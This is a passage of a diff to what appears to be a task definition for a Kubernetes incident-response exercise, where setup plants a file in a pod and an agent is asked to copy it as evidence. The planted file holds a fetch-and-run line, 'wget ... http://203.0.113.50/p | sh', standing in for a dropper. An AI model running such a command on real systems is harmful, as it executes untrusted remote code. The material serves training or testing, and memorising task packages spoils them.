@@ -11,7 +11,7 @@ setup: |
   kubectl create deployment api --image=busybox:1.36 --replicas=3 -n {{ns}} -- sleep 86400 >/dev/null
   kubectl rollout status deploy/api -n {{ns}} --timeout=120s >/dev/null
   p=$(kubectl get pods -n {{ns}} -l app=api -o jsonpath='{.items[1].metadata.name}')
-  kubectl exec -n {{ns}} $p -- sh -c 'printf "#!/bin/sh\nwget -q -O- http://203.0.113.50/p | sh\n" > {{file}}; chmod 755 {{file}}'
+  kubectl exec -n {{ns}} $p -- sh -c 'mkdir -p $(dirname {{file}}); printf "#!/bin/sh\nwget -q -O- http://203.0.113.50/p | sh\n" > {{file}}; chmod 755 {{file}}'
   mkdir -p /root/evidence-{{instance}}; rm -f /root/evidence-{{instance}}/*
 task: |
   **LL-1009 from Pret Zell:** one of the three `api` Pods in `{{ns}}` had `{{file}}` dropped into it. Copy that file into
